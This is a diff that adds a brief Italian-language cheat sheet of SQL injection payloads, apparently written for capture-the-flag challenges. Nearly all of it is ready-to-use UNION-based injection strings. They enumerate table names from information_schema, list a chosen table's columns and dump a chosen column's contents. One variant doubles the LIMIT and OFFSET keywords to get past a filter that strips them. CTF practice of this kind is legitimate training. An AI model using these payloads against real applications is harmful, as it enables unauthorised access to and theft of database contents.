@@ -1,0 +1,17 @@
+mi da la lista delle tabelle, non serve né limits né offset, tranne che non lo richiede la chall:
+
+ ' UNION SELECT table_name FROM information_schema.tables LIMILIMITT 1 OFFOFFSETSET 1 -- -
+
+ ' UNION SELECT table_name FROM information_schema.tables -- -
+
+
+
+ti stampa la lista delle colonne della tabella che hai deciso:
+
+ ' UNION SELECT column_name FROM information_schema.columns WHERE table_name = 'nome_tabella' -- -
+
+
+
+ti stampa il contenuto della colonna che hai deciso:	
+
+ ' UNION SELECT nome_colonna FROM nome_tabella -- -
